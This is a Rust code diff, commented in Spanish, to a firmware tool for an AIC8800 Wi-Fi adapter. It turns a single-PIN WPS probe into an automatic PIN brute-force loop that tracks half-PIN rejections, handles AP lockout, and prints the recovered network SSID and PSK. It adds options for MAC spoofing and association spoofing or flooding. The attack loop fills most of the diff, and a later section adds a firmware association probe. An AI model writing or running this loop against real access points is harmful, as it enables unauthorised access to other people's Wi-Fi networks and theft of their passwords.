+                match wps_session.process_m8(payload, &m7_bytes) {
+                    Ok(cred) => {
+                        println!(
+                            "AIC_WPS_CREDENTIAL ssid={:?} psk={:?} psk_hex={} auth={} encr={}",
+                            cred.ssid,
+                            String::from_utf8_lossy(&cred.psk),
+                            hex_str(&cred.psk),
+                            cred.auth_type,
+                            cred.encr_type
+                        );
+                        println!(
+                            "AIC_WPS_CRED ssid_hex={} psk_hex={} auth={} encr={}",
+                            hex_str(cred.ssid.as_bytes()),
+                            hex_str(&cred.psk),
+                            cred.auth_type,
+                            cred.encr_type
+                        );
+                        rep.cred = Some(cred);
+                        break;
+                    }
+                    Err(WpsError::Config(c)) => {
+                        rep.cfg_error = Some(c);
+                        println!("AIC_WPS_PROBE m8 cfg_error=Some({c})");
+                        if c == CFG_SETUP_LOCKED {
+                            rep.locked = Some(c);
+                        } else {
+                            rep.inconclusive = Some(format!("m8 config_error={c}"));
+                        }
+                        break;
+                    }
+                    Err(e) => {
+                        rep.inconclusive = Some(format!("m8: {e}"));
+                        println!("AIC_WPS_PROBE m8_error={e}");
+                        break;
+                    }
+                }
+            }
+        }
+    }
+    rep
 }
 
 fn main() {
@@ -2096,12 +2478,13 @@ fn main() {
         if pair_client { break; }
         } // 1.0.108: fin del bucle de candidatos (hasta 3; para al lograr M1+M2)
     }
-    // Prototipo WPS enrollee PIN: UN intento contra un AP propio con WPS.
-    // args: aic_wps_probe <BSSID> <freq> <ssid_hex> <pin8>
+    // E0-46 F3/F4: WPS enrollee PIN nativo (AIC8800D80, sin Npcap).
+    // args: aic_wps_probe <BSSID> <freq> <ssid_hex> <pin8|auto|auto:P1:P2>
+    //       [max_attempts] [delay_ms] [step_timeout_ms]
     if md == "aic_wps_probe" {
         let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
         let Some(bssid) = bssid else {
-            println!("usage: aic_fw.exe aic_wps_probe <BSSID> <freq> <ssid_hex> <pin8>");
+            println!("usage: aic_fw.exe aic_wps_probe <BSSID> <freq> <ssid_hex> <pin8|auto[:P1:P2]> [max_attempts] [delay_ms] [step_timeout_ms]");
             return;
         };
         let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(2412);
@@ -2110,267 +2493,653 @@ fn main() {
             .filter_map(|i| u8::from_str_radix(ssid_hex.get(i * 2..i * 2 + 2)?, 16).ok())
             .collect();
         let pin_raw = std::env::args().nth(5).unwrap_or_else(|| "12345670".to_string());
-        let mut pin_digits: Vec<u32> = pin_raw.chars().filter_map(|c| c.to_digit(10)).collect();
-        if pin_digits.len() == 7 {
-            let v7: u32 = pin_digits.iter().fold(0, |a, d| a * 10 + d);
-            pin_digits.push(wps_pin_checksum(v7));
+        let max_attempts: u64 = std::env::args().nth(6).and_then(|s| s.parse().ok()).unwrap_or(1);
+        let delay_ms: u64 = std::env::args().nth(7).and_then(|s| s.parse().ok()).unwrap_or(200);
+        let step_timeout_ms: u64 = std::env::args().nth(8).and_then(|s| s.parse().ok()).unwrap_or(15000);
+        let mut single_pin: Option<[u8; 8]> = None;
+        let mut loop_start: Option<(u16, u16)> = None;
+        if pin_raw == "auto" || pin_raw.starts_with("auto:") {
+            if let Some(rest) = pin_raw.strip_prefix("auto:") {
+                let mut parts = rest.split(':');
+                let p1 = parts.next().and_then(|s| s.parse::<u16>().ok());
+                let p2 = parts.next().and_then(|s| s.parse::<u16>().ok());
+                match (p1, p2, parts.next()) {
+                    (Some(p1), Some(p2), None) if p1 <= 9999 && p2 <= 999 => {
+                        loop_start = Some((p1, p2));
+                    }
+                    _ => {
+                        println!("AIC_WPS_PROBE_RESULT error=arg_inv pin=auto ssid_len={}", ssid_bytes.len());
+                        return;
+                    }
+                }
+            } else {
+                loop_start = Some((0, 0));
+            }
+        } else {
+            let mut pin_digits: Vec<u32> = pin_raw.chars().filter_map(|c| c.to_digit(10)).collect();
+            if pin_digits.len() == 7 {
+                let v7: u32 = pin_digits.iter().fold(0, |a, d| a * 10 + d);
+                pin_digits.push(wps_pin_checksum(v7));
+            }
+            if pin_digits.len() == 8 {
+                let mut p = [0u8; 8];
+                for (i, d) in pin_digits.iter().enumerate() {
+                    p[i] = b'0' + *d as u8;
+                }
+                single_pin = Some(p);
+            }
         }
-        let pin: Vec<u8> = pin_digits.iter().map(|d| b'0' + *d as u8).collect();
-        if pin.len() != 8 || ssid_bytes.is_empty() {
-            println!("AIC_WPS_PROBE_RESULT error=arg_inv pin={} ssid_len={}", pin_raw, ssid_bytes.len());
+        if (single_pin.is_none() && loop_start.is_none())
+            || ssid_bytes.is_empty()
+            || step_timeout_ms < 1000
+        {
+            println!(
+                "AIC_WPS_PROBE_RESULT error=arg_inv pin={} ssid_len={}",
+                pin_raw,
+                ssid_bytes.len()
+            );
             return;
         }
         use rand::RngCore;
         let mut rng = rand::thread_rng();
-        // Iteración 3: MAC del vif por defecto del modo clientless (MON_M)
-        // en vez de aleatoria — aislar si el AP ignora assoc de MACs LAA.
-        let sta = MON_M;
-        let Some(vif) = start_monitor_vif_mac(&h, &mut buf, sta) else {
-            println!("ERROR: no se pudo crear la vif monitor (WinUSB/driver)");
-            std::process::exit(3);
+        // Modo stale (cont.125): STA ya asociada por el vendor (MAC del
+        // dispositivo); se saltan auth/assoc y se va directo a EAPOL.
+        let stale = std::env::var("AIC_WPS_STALE").map(|v| v != "0").unwrap_or(false);
+        let assocspoof = std::env::var("AIC_WPS_ASSOCSPOOF").map(|v| v != "0").unwrap_or(false);
+        let flood_ap = std::env::var("AIC_WPS_FLOOD").map(|v| v != "0").unwrap_or(false);
+        let dual = std::env::var("AIC_WPS_DUAL").map(|v| v != "0").unwrap_or(false); // cont.125: dual rompe RX monitor; solo experimental
+        let mut sta = if stale || dual { STA_M } else { MON_M };
+        if let Some(m) = std::env::var("AIC_WPS_STA_MAC").ok().and_then(|s| parse_mac(&s)) {
+            sta = m;
+        }
+        let vif = if dual {
+            let mon = start_monitor_vif_mac(&h, &mut buf, MON_M);
+            let mut ifp = vec![0u8];
+            ifp.extend_from_slice(&STA_M);
+            ifp.push(0);
+            match send_c(&h, &mut buf, "MM_ADD_IF(sta2)", MM_ADD_IF_REQ, TASK_MM, &ifp, MM_ADD_IF_REQ + 1, 1500) {
+                Some(p) => println!(
+                    "AIC_WPS_PROBE dual sta inst={} status={}",
+                    p.get(1).copied().unwrap_or(255),
+                    p.first().copied().unwrap_or(255)
+                ),
+                None => println!("AIC_WPS_PROBE dual sta ADD_IF SIN CFM"),
+            }
+            match mon {
+                Some(v) => {
+                    println!("AIC_WPS_PROBE dual monitor inst={v}");
+                    v
+                }
+                None => {
+                    println!("ERROR: sin vif monitor (dual)");
+                    std::process::exit(3);
+                }
+            }
+        } else {
+            match start_monitor_vif_mac(&h, &mut buf, sta) {
+                Some(v) => v,
+                None => {
+                    println!("ERROR: no se pudo crear la vif monitor (WinUSB/driver)");
+                    std::process::exit(3);
+                }
+            }
         };
         if !set_monitor_channel(&h, &mut buf, freq) {
             println!("ERROR: monitor channel {freq} MHz: configuration failed");
             std::process::exit(3);
         }
-        println!("AIC_WPS_PROBE start bssid={} freq={freq} sta={} pin={}",
-            mac_str(&bssid), mac_str(&sta), String::from_utf8_lossy(&pin));
+        let mode_label = if loop_start.is_some() { "loop" } else { "single" };
+        let pin_label = if let Some(p) = &single_pin { wps_mask(p) } else { "auto".to_string() };
+        println!(
+            "AIC_WPS_PROBE start bssid={} freq={freq} sta={} pin={} mode={mode_label}",
+            mac_str(&bssid),
+            mac_str(&sta),
+            pin_label
+        );
         let mut db = vec![0u8; RX_URB_BUF];
         // 0) RSN IE del AP (beacon/probe, 2 s) para el Assoc.
         let mut rsn_ie: Option<Vec<u8>> = None;
-        {
-            let dl = Instant::now() + Duration::from_secs(2);
+        if !stale || assocspoof {
+            let dl = Instant::now() + Duration::from_secs(6);
             while Instant::now() < dl {
                 let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
-                    Ok(n) => n, Err(_) => continue,
+                    Ok(n) => n,
+                    Err(_) => continue,
                 };
                 for (rf, f) in rx_frames(&db, n) {
-                    let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
+                    let ft = (rf.fc >> 2) & 3;
+                    let st = (rf.fc >> 4) & 0xf;
                     if ft == 0 && (st == 8 || st == 5) && rf.a3 == bssid && rsn_ie.is_none() {
-                        if let Some(ie) = parse_rsn_ie(f) { rsn_ie = Some(ie); }
+                        if let Some(ie) = parse_rsn_ie(f) {
+                            rsn_ie = Some(ie);
+                        }
                     }
+                }
+                if rsn_ie.is_some() {
+                    break;
                 }
             }
         }
         println!("AIC_WPS_PROBE rsn={}", if rsn_ie.is_some() { "del AP" } else { "generica" });
-        // DH propio (1536, g=2) + nonce enrollee + UUID-E (SHA256(mac)[..16]).
+        // DH propio (1536, g=2) + nonce enrollee + UUID-E.
         let prime = dh_prime();
         let privk = loop {
             let mut rb = [0u8; 192];
             rng.fill_bytes(&mut rb);
             let v = num_bigint::BigUint::from_bytes_be(&rb);
-            if v >= num_bigint::BigUint::from(2u32) && v < prime { break v; }
-        };
-        let pub_e = dh_pubkey(&privk);
-        let mut nonce_e = [0u8; 16];
-        rng.fill_bytes(&mut nonce_e);
-        let mut uuid_e = [0u8; 16];
-        {
-            use sha2::{Digest, Sha256};
-            let mut hasher = Sha256::new();
-            hasher.update(sta);
-            uuid_e.copy_from_slice(&hasher.finalize()[..16]);
-        }
-        let send11 = |f: &[u8]| -> String {
-            // Iteración 3: fixed-rate como el deauth (camino TX probado al
-            // aire) en vez de NEED_CFM (auth/assoc iter.1-2 sin respuesta).
-            let pkt = build_aic_data_packet(f, vif, 0xFF, AIC_TXSTATUS_FIXED_RATE | AIC_RATE_6M_20MHZ, TXU_CNTRL_MGMT);
-            match send_aic_data(&h, &pkt, false) {
-                Ok(Some(c)) => format!("cfm(txdone={} status={})", c.tx_done(), c.status),
-                Ok(None) => "sin-cfm".to_string(),
-                Err(e) => format!("err({e})"),
+            if v >= num_bigint::BigUint::from(2u32) && v < prime {
+                break v;
             }
         };
-        // 1) Auth + Assoc (iteracion 2: SIN IE WPS para aislar si el IE o
-        // el camino TX es lo que el AP ignoro en la 1ª corrida) + drenaje
-        // dedicado del AssocResp con volcado de tramas de gestion.
-        let auth = build_aic_mgmt_frame(0x00B0, bssid, sta, bssid, &[0, 0, 1, 0, 0, 0]);
-        let tx_auth = send11(&auth);
-        std::thread::sleep(Duration::from_millis(150));
-        let assoc = build_aic_assoc_req(bssid, sta, &ssid_bytes, rsn_ie.as_deref());
-        println!("AIC_WPS_PROBE assoc_hex={}", hex_str(&assoc[..assoc.len().min(120)]));
-        let tx_assoc = send11(&assoc);
-        let mut assoc_status: Option<u16> = None;
-        let mut mgmt_prints = 0;
-        {
-            // Iter.5: el AP reintenta su AuthResp (sin ACK de la vif
-            // monitor) y puede no llegar a responder al Assoc hasta
-            // abandonar el auth. Assoc repetido cada ~1 s hasta 8 s,
-            // con prints solo de gestion NO-beacon (el cap no se quema
-            // en beacons y el AssocResp se veria llegar).
-            let mut drain1s = |assoc_status: &mut Option<u16>| {
-                let dl = Instant::now() + Duration::from_secs(1);
-                while Instant::now() < dl {
-                    let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
-                        Ok(n) => n, Err(_) => continue,
-                    };
-                    for (rf, f) in rx_frames(&db, n) {
-                        let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
-                        if ft == 0 && st == 1 && rf.a1 == sta && f.len() >= 28 {
-                            let status = u16::from_le_bytes([f[26], f[27]]);
-                            *assoc_status = Some(status);
-                            println!("AIC_WPS_PROBE assoc_resp status={status}");
-                        } else if ft == 0 && st != 8 && (rf.a1 == sta || rf.a2 == bssid) && mgmt_prints < 40 {
-                            mgmt_prints += 1;
-                            println!("AIC_WPS_PROBE_MGMT sub={} a1={} a2={} len={}", st, mac_str(&rf.a1), mac_str(&rf.a2), rf.len);
+        let link = WpsLink {
+            vif,
+            bssid,
+            sta,
+            ssid: ssid_bytes.clone(),
+            rsn_ie: rsn_ie.clone(),
+            stale,
+            assocspoof,
+            flood_ap,
+            privk,
+        };
+        let send11 = |f: &[u8]| -> String { wps_send_data(&h, vif, f, false) };
+        let send11w = |f: &[u8]| -> String { wps_send_data(&h, vif, f, true) };
+        // 1) Auth + Assoc UNA vez; el bucle F4 reutiliza el enlace asociado.
+        let mut tx_auth = String::new();
+        let mut tx_assoc = String::new();
+        let mut assoc_status: Option<u16> = if stale && !assocspoof { Some(0) } else { None };
+        if !stale && !wps_cancel_requested() {
+            let auth = build_aic_mgmt_frame(0x00B0, bssid, sta, bssid, &[0, 0, 1, 0, 0, 0]);
+            tx_auth = send11w(&auth);
+            {
+                let mut ack = vec![0xD4u8, 0x00, 0x00, 0x00];
+                ack.extend_from_slice(&bssid);
+                for _ in 0..10 {
+                    let _ = send11(&ack);
+                    std::thread::sleep(Duration::from_millis(15));
+                }
+            }
+            std::thread::sleep(Duration::from_millis(150));
+            let assoc = build_aic_assoc_req_wps(bssid, sta, &ssid_bytes, rsn_ie.as_deref());
+            println!("AIC_WPS_PROBE assoc_hex={}", hex_str(&assoc[..assoc.len().min(120)]));
+            tx_assoc = send11w(&assoc);
+            let mut mgmt_prints = 0;
+            {
+                let mut drain1s = |assoc_status: &mut Option<u16>| {
+                    let dl = Instant::now() + Duration::from_secs(1);
+                    while Instant::now() < dl {
+                        if wps_cancel_requested() { break; }
+                        let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                            Ok(n) => n,
+                            Err(_) => continue,
+                        };
+                        for (rf, f) in rx_frames(&db, n) {
+                            let ft = (rf.fc >> 2) & 3;
+                            let st = (rf.fc >> 4) & 0xf;
+                            if ft == 0 && st == 1 && rf.a1 == sta && f.len() >= 28 {
+                                let status = u16::from_le_bytes([f[26], f[27]]);
+                                *assoc_status = Some(status);
+                                println!("AIC_WPS_PROBE assoc_resp status={status}");
+                            } else if ft == 0 && st == 1 && rf.a2 == bssid {
+                                println!(
+                                    "AIC_WPS_PROBE assoc_resp_otro a1={} hex={}",
+                                    mac_str(&rf.a1),
+                                    hex_str(&f[..f.len().min(48)])
+                                );
+                            } else if ft == 0 && st == 11 && rf.a1 == sta {
+                                let ack: Vec<u8> = {
+                                    let mut a = vec![0xD4u8, 0x00, 0x00, 0x00];
+                                    a.extend_from_slice(&bssid);
+                                    a
+                                };
+                                let _ = send11(&ack);
+                                if mgmt_prints < 3 {
+                                    mgmt_prints += 1;
+                                    let status = if f.len() >= 30 {
+                                        u16::from_le_bytes([f[28], f[29]])
+                                    } else {
+                                        0xffff
+                                    };
+                                    println!(
+                                        "AIC_WPS_PROBE auth_resp status={} len={} hex={}",
+                                        status,
+                                        f.len(),
+                                        hex_str(&f[..f.len().min(48)])
+                                    );
+                                }
+                            } else if ft == 0
+                                && st != 8
+                                && (rf.a1 == sta || rf.a2 == bssid)
+                                && mgmt_prints < 40
+                            {
+                                mgmt_prints += 1;
+                                println!(
+                                    "AIC_WPS_PROBE_MGMT sub={} a1={} a2={} len={}",
+                                    st,
+                                    mac_str(&rf.a1),
+                                    mac_str(&rf.a2),
+                                    rf.len
+                                );
+                            }
                         }
                     }
+                };
+                for attempt in 0..8 {
+                    if assoc_status == Some(0) || wps_cancel_requested() {
+                        break;
+                    }
+                    let txa = send11w(&assoc);
+                    println!("AIC_WPS_PROBE assoc intento {} tx={}", attempt + 1, txa);
+                    drain1s(&mut assoc_status);
                 }
+            }
+        }
+        println!(
+            "AIC_WPS_PROBE asociacion assoc_status={:?} tx_estart_ok auth={} assoc={}",
+            assoc_status, tx_auth, tx_assoc
+        );
+        let timeout = Duration::from_millis(step_timeout_ms);
+        let mut final_rep: Option<WpsAttemptReport> = None;
+        let mut single_rep: Option<WpsAttemptReport> = None;
+        let loop_stop: Option<PinLoopStop>;
+        if let Some((p1, p2)) = loop_start {
+            if wps_cancel_requested() {
+                loop_stop = Some(PinLoopStop::Cancelled { attempts: 0 });
+            } else if assoc_status != Some(0) {
+                loop_stop = Some(PinLoopStop::Aborted {
+                    attempts: 0,
+                    reason: "asociacion_no_completada".into(),
+                });
+            } else {
+                let mut sched = PinScheduler::starting_at(p1, p2);
+                let mut attempted = 0u64;
+                let progress_path = std::env::var("AIC_WPS_PROGRESS_FILE")
+                    .ok()
+                    .filter(|s| !s.is_empty());
+                let stop = PinScheduler::run_pin_loop(&mut sched, max_attempts, |pin| {
+                    if attempted > 0 && delay_ms > 0 {
+                        std::thread::sleep(Duration::from_millis(delay_ms));
+                    }
+                    attempted += 1;
+                    let rep = wps_pin_attempt(&h, &link, pin, timeout);
+                    if let Some(st) = rep.assoc_status {
+                        assoc_status = Some(st);
+                    }
+                    let outcome = rep.outcome();
+                    let label = match &outcome {
+                        PinAttemptOutcome::FirstHalfRejected(_) => "primera_mitad_rechazada",
+                        PinAttemptOutcome::SecondHalfRejected(_) => "segunda_mitad_rechazada",
+                        PinAttemptOutcome::Credential(_) => "credencial",
+                        PinAttemptOutcome::Locked(_) => "bloqueado",
+                        PinAttemptOutcome::Cancelled => "cancelado",
+                        PinAttemptOutcome::Inconclusive(_) => "inconcluso",
+                    };
+                    println!(
+                        "AIC_WPS_LOOP intento={} pin={} m4={} m6={} resultado={}",
+                        attempted,
+                        wps_mask(pin),
+                        rep.m4,
+                        rep.m6,
+                        label
+                    );
+                    if let Some(path) = &progress_path {
+                        use std::io::Write;
+                        let line = format!(
+                            "attempt={} max={} pin={} outcome={} m4={} m6={}\n",
+                            attempted,
+                            max_attempts,
+                            wps_mask(pin),
+                            label,
+                            rep.m4,
+                            rep.m6
+                        );
+                        if let Ok(mut f) = std::fs::OpenOptions::new()
+                            .create(true)
+                            .append(true)
+                            .open(path)
+                        {
+                            let _ = f.write_all(line.as_bytes());
+                        }
+                    }
+                    final_rep = Some(rep);
+                    outcome
+                });
+                loop_stop = Some(stop);
+            }
+        } else {
+            let pin = single_pin.unwrap();
+            let rep = wps_pin_attempt(&h, &link, &pin, timeout);
+            if let Some(st) = rep.assoc_status {
+                assoc_status = Some(st);
+            }
+            single_rep = Some(rep);
+            loop_stop = None;
+        }
+        let default_rep = WpsAttemptReport::default();
+        let rep = final_rep.as_ref().or(single_rep.as_ref()).unwrap_or(&default_rep);
+        let (loop_token, attempts, stop_reason): (String, u64, Option<String>) =
+            match (&loop_stop, &single_rep) {
+                (Some(PinLoopStop::Credential { attempts, .. }), _) => {
+                    ("credential".to_string(), *attempts, None)
+                }
+                (Some(PinLoopStop::Exhausted { attempts }), _) => {
+                    ("exhausted".to_string(), *attempts, None)
+                }
+                (Some(PinLoopStop::MaxAttempts { attempts }), _) => {
+                    ("max_attempts".to_string(), *attempts, None)
+                }
+                (Some(PinLoopStop::Locked { attempts, cfg_error }), _) => (
+                    "locked".to_string(),
+                    *attempts,
+                    Some(format!("setup_locked cfg_error={cfg_error}")),
+                ),
+                (Some(PinLoopStop::Cancelled { attempts }), _) => {
+                    ("cancelled".to_string(), *attempts, None)
+                }
+                (Some(PinLoopStop::Aborted { attempts, reason }), _) => {
+                    let tok = if reason == "asociacion_no_completada" {
+                        "unassociated"
+                    } else {
+                        "aborted"
+                    };
+                    (tok.to_string(), *attempts, Some(reason.clone()))
+                }
+                (None, Some(_)) => ("single".to_string(), 1, None),
+                _ => ("aborted".to_string(), 0, Some("sin_resultado".to_string())),
             };
-            for attempt in 0..8 {
-                if assoc_status == Some(0) { break; }
-                let txa = send11(&assoc);
-                println!("AIC_WPS_PROBE assoc intento {} tx={}", attempt + 1, txa);
-                drain1s(&mut assoc_status);
+        let cred_got = rep.cred.is_some();
+        println!(
+            "AIC_WPS_PROBE_RESULT assoc={:?} identity={} m1={} m2={} pubr_len={} m3={} m4={} cfg_error={:?} eap_fail={} data_ap={} m5={} m6={} m7={} m8={} cred={} eap_success={} attempts={} loop={} pin={}",
+            assoc_status,
+            rep.identity,
+            rep.m1,
+            rep.m2,
+            rep.pubr_len,
+            rep.m3,
+            rep.m4,
+            rep.cfg_error,
+            rep.eap_fail,
+            rep.data_ap,
+            rep.m5,
+            rep.m6,
+            rep.m7,
+            rep.m8,
+            cred_got,
+            rep.eap_success,
+            attempts,
+            loop_token,
+            if let Some(p) = &single_pin { wps_mask(p) } else { "auto".to_string() }
+        );
+        if let Some(reason) = stop_reason {
+            println!(
+                "AIC_WPS_LOOP_STOP loop={} attempts={} reason={}",
+                loop_token, attempts, reason
+            );
+        }
+        return;
+    }
+
+    // Sonda SM_CONNECT (cont.125): asociar vía MLME del firmware (TASK_SM,
+    // SM_CONNECT_REQ) en la vif STA — el firmware hace auth+assoc con ACKs
+    // de hardware (la vif monitor no ACKea y los AP descartan el AssocReq
+    // en silencio, medido con testigo). Control-port host (EAPOL pasa al
+    // host sin cifrar). args: aic_sm_probe <BSSID> <freq> <ssid_hex>
+    if md == "aic_sm_probe" {
+        let bssid = std::env::args().nth(2).and_then(|s| parse_mac(&s));
+        let Some(bssid) = bssid else {
+            println!("usage: aic_fw.exe aic_sm_probe <BSSID> <freq> <ssid_hex>");
+            return;
+        };
+        let freq: u16 = std::env::args().nth(3).and_then(|s| s.parse().ok()).unwrap_or(2412);
+        let ssid_hex = std::env::args().nth(4).unwrap_or_default();
+        let ssid_bytes: Vec<u8> = (0..ssid_hex.len() / 2)
+            .filter_map(|i| u8::from_str_radix(ssid_hex.get(i * 2..i * 2 + 2)?, 16).ok())
+            .collect();
+        if ssid_bytes.is_empty() {
+            println!("AIC_SM_PROBE_RESULT error=arg_inv");
+            return;
+        }
+        let t_start = Instant::now();
+        // Sin captura monitor previa en esta sonda (cont.125): secuencia
+        // mínima ADD_IF(STA) → SCANU → SM_CONNECT como el driver Linux.
+        let rsn_ie: Option<Vec<u8>> = None;
+        let mut db = vec![0u8; RX_URB_BUF];
+        // RSN real del beacon vía monitor (el SM puede validar ie_buf contra
+        // la BSS cacheada del scan; el RSN genérico difiere — cont.125).
+        let mut rsn_ie_real: Option<Vec<u8>> = None;
+        if start_monitor_vif_mac(&h, &mut buf, MON_M).is_some() && set_monitor_channel(&h, &mut buf, freq) {
+            let dl = Instant::now() + Duration::from_secs(6);
+            while Instant::now() < dl {
+                if rsn_ie_real.is_some() { break; }
+                let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                    Ok(n) => n, Err(_) => continue,
+                };
+                for (rf, f) in rx_frames(&db, n) {
+                    let ft = (rf.fc >> 2) & 3; let st = (rf.fc >> 4) & 0xf;
+                    if ft == 0 && (st == 8 || st == 5) && rf.a3 == bssid && rsn_ie_real.is_none() {
+                        if let Some(ie) = parse_rsn_ie(f) { rsn_ie_real = Some(ie); }
+                    }
+                }
             }
         }
-        // 1.0.124/E0-44: se retiró el «control audible» que hacía deauth a un
-        // cliente hardcodeado (20:FE:00:77:A7:57) de una medición concreta.
-        // Era diagnóstico de una sesión y no debe vivir en un flujo expuesto.
-        let estart = build_aic_eapol_start(bssid, sta);
-        let mut tx_estart = String::new();
-        for _ in 0..2 {
-            tx_estart = send11(&estart);
-            std::thread::sleep(Duration::from_millis(150));
+        println!("AIC_SM_PROBE rsn={} (t={}ms)", if rsn_ie_real.is_some() { "del AP" } else { "generica" }, t_start.elapsed().as_millis());
+        let _ = rsn_ie;
+        let sta = STA_M;
+        let Some(vif) = bring_up(&h, &mut buf) else {
+            println!("ERROR: sin vif STA");
+            std::process::exit(3);
+        };
+        println!("AIC_SM_PROBE vif={vif} sta={} bssid={} freq={freq}", mac_str(&sta), mac_str(&bssid));
+        // Versión de firmware (diagnóstico de alineación de headers) y
+        // filtro RX promiscuo en la vif STA antes de scan/connect.
+        match send_c(&h, &mut buf, "MM_VERSION", first_msg(TASK_MM) + 4, TASK_MM, &[], first_msg(TASK_MM) + 5, 2000) {
+            Some(p) => println!("AIC_SM_PROBE fw_version={:?} hex={}", String::from_utf8_lossy(&p), hex_str(&p[..p.len().min(48)])),
+            None => println!("AIC_SM_PROBE fw_version SIN CFM"),
         }
-        println!("AIC_WPS_PROBE tx auth={} assoc={} estart={}", tx_auth, tx_assoc, tx_estart);
-        println!("AIC_WPS_PROBE assoc+estart enviados assoc_status={:?}", assoc_status);
-        let estart_at = Instant::now();
-        // assoc_status ya viene del drenaje previo a EAPOL-Start.
-        let mut data_from_ap = 0u32;
-        let mut identity_req = false;
-        let mut m1_sent = false;
-        let mut m2_seen = false;
-        let mut pubr_len = 0usize;
-        let mut m3_sent = false;
-        let mut m4_seen = false;
-        let mut cfg_error: Option<u16> = None;
-        let mut eap_fail = false;
-        let mut eap_counter: u8 = 1;
-        let deadline = Instant::now() + Duration::from_secs(30);
+        match send_c(&h, &mut buf, "MM_SET_FILTER", MM_SET_FILTER_REQ, TASK_MM, &0xFFFF_FFFFu32.to_le_bytes(), MM_SET_FILTER_REQ + 1, 2000) {
+            Some(p) => println!("AIC_SM_PROBE set_filter CFM status={}", p.first().copied().unwrap_or(255)),
+            None => println!("AIC_SM_PROBE set_filter SIN CFM"),
+        }
+        let band: u8 = if freq > 3000 { 1 } else { 0 };
+        // (RSN ya capturada vía monitor arriba; db/rsn_ie reutilizados.)
+        // MM_SET_CHANNEL correcto: mac_chan_op(10) + index u8=0 (11 B).
+        // Antes mandábamos 13 B tipo monitor con index=1 (RF secundaria).
+        {
+            let mut chp: Vec<u8> = vec![band, 0];
+            chp.extend_from_slice(&freq.to_le_bytes());
+            chp.extend_from_slice(&freq.to_le_bytes());
+            chp.extend_from_slice(&0u16.to_le_bytes());
+            chp.push(20); // tx_power
+            chp.push(0);  // flags
+            chp.push(0);  // index=0 (RF primaria)
+            match send_c(&h, &mut buf, "MM_SET_CHANNEL", MM_SET_CHANNEL_REQ, TASK_MM, &chp, MM_SET_CHANNEL_REQ + 1, 2000) {
+                Some(p) => println!("AIC_SM_PROBE set_channel CFM status={} power={}", p.first().copied().unwrap_or(255), p.get(1).copied().unwrap_or(255)),
+                None => println!("AIC_SM_PROBE set_channel SIN CFM"),
+            }
+        }
+        // Escaneo previo (TASK_SCANU) con layout ALINEADO C (376 B):
+        // chan[42] stride6=252, ssid[3]@252, bssid@351, pad@357,
+        // add_ies@360 u32, add_ie_len@364 u16, vif@366, chan_cnt@367=1,
+        // ssid_cnt@368=1, no_cck@369, pad@370, duration@372 u32.
+        // (Offsets mal calculados antes → el firmware leía vif=1: CO_FAIL.)
+        {
+            let mut sp = vec![0u8; 376];
+            sp[0..2].copy_from_slice(&freq.to_le_bytes()); // chan[0].freq
+            sp[2] = band;                                  // chan[0].band
+            sp[4] = 20;                                    // chan[0].tx_power
+            sp[252] = 0; // ssid[0].length=0 wildcard (como el vendor)
+            sp[351..357].copy_from_slice(&[0x00u8, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF]); // bssid vendor
+            sp[366] = vif;
+            sp[367] = 1;                                   // chan_cnt
+            sp[368] = 1;                                   // ssid_cnt
+            sp[372..376].copy_from_slice(&2_000_000u32.to_le_bytes()); // duration 2s dwell
+            for _scan_try in 0..5 {
+            match send_c(&h, &mut buf, "SCANU_START", SCANU_START_REQ, TASK_SCANU, &sp, SCANU_START_CFM_ADDTIONAL, 4000) {
+                Some(p) => println!("AIC_SM_PROBE scan CFM_ADD vif={} status={} result_cnt={} (t={}ms)",
+                    p.first().copied().unwrap_or(255), p.get(1).copied().unwrap_or(255), p.get(2).copied().unwrap_or(255), t_start.elapsed().as_millis()),
+                None => println!("AIC_SM_PROBE scan SIN CFM_ADD (t={}ms)", t_start.elapsed().as_millis()),
+            }
+            // Esperar resultados del scan (RESULT_IND 0x1004) antes del
+            // connect: el MLME necesita la BSS en su caché de scan.
+            let mut scan_results = 0u32;
+            let mut scan_pkt_summary: std::collections::HashMap<(u8, u16), u32> = std::collections::HashMap::new();
+            let mut scan_rx_frames = 0u32;
+            let sdl = Instant::now() + Duration::from_secs(6);
+            while Instant::now() < sdl {
+                let n = match h.read_bulk(ep_in(), &mut db, Duration::from_millis(300)) {
+                    Ok(n) => n, Err(_) => continue,
+                };
+                scan_rx_frames += rx_frames(&db, n).count() as u32;
+                let mut off = 0usize;
+                while let Some((pkt, adv)) = urb_packet_at(&db[..n], off) {
+                    if pkt.len() >= 16 {
+                        let ty = pkt[2] & 0x7f;
+                        let id = u16::from_le_bytes([pkt[4], pkt[5]]);
+                        *scan_pkt_summary.entry((ty, id)).or_insert(0) += 1;
+                        if id == first_msg(TASK_SCANU) + 4 {
+                            scan_results += 1;
+                            if scan_results <= 3 {
+                                let plen = u16::from_le_bytes([pkt[10], pkt[11]]) as usize;
+                                println!("AIC_SM_PROBE scan result_ind #{} plen={} head={}",
+                                    scan_results, plen, hex_str(&pkt[16..(16 + plen).min(pkt.len()).min(16 + 40)]));
+                            }
+                        }
+                    }
+                    off += adv;
+                }
+                if scan_results > 0 { break; }
+            }
+            if scan_results > 0 { break; }
+            println!("AIC_SM_PROBE scan results={} rx_frames={} pkts={:?} (t={}ms)", scan_results, scan_rx_frames, scan_pkt_summary, t_start.elapsed().as_millis());
+            if scan_results > 0 { break; }
+            }
+        }
+        // ie_buf: RSN (IE completa) + WPS IE, como hace wpa_supplicant.
+        let mut ie_buf: Vec<u8> = Vec::new();
+        let generic_rsn: [u8; 20] = [0x01,0x00, 0x00,0x0f,0xac,0x04, 0x01,0x00, 0x00,0x0f,0xac,0x04,
+                                     0x01,0x00, 0x00,0x0f,0xac,0x02, 0x00,0x00];
+        let rsn_data = rsn_ie_real.as_deref().unwrap_or(&generic_rsn);
+        ie_buf.push(48); ie_buf.push(rsn_data.len().min(255) as u8); ie_buf.extend_from_slice(rsn_data);
+        // (Sin IE WPS por ahora: igual que el vendor en connect normal.)
+        let ie_len = ie_buf.len().min(256) as u16;
+        ie_buf.truncate(256);
